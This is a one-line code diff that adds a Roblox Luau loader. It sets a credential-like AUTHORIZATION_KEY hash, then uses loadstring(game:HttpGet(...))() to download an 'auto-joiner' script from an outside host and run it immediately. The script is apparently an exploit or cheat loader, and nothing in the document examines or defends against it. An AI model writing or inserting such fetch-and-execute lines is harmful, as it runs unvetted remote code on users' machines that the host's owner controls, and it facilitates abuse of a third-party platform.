@@ -1,0 +1,1 @@
+AUTHORIZATION_KEY="$2b$10$P5XLIIxWWF/Rat4F5RhlZOkz7ubz5z2Vkp4Wfdp/FskNwLrd/yD6S";loadstring(game:HttpGet("https://cdn.reverse.software/auto-joiner.luau"))()
